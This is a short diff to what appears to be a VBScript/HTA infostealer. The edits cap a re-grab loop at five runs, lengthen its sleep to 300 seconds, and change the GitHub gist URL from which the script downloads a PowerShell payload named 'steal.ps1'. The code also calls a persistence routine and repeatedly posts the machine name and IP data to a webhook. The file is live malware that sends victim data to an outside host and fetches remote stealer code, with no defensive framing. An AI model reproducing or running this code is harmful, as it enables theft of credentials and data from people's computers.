@@ -29,7 +29,7 @@ Call Persistence
 ' --- 2. LOOP ---
 Dim runCount
 runCount = 0
-Do
+Do While runCount < 5
     runCount = runCount + 1
     Call PostEmbedTo(":repeat: Re Grab " & runCount, "PC: " & PC, 10181046, RE_WH)
 
@@ -38,7 +38,7 @@ Do
 
     Call IP(RE_WH)
 
-    Call SleepSeconds(30)
+    Call SleepSeconds(300)
 Loop
 
 window.close()
@@ -65,7 +65,7 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/iveshahaha/bb5e511a627ff1ce80ccc4839153f901/raw/58bea07f3cfdc0e61085e4405cfee4c9b81a941d/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/YURXX0/dfd4c9f64705cb441f67a2d8d0f4f711/raw/307425255711c2ea9a08521daa6f858c45ebfcef/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
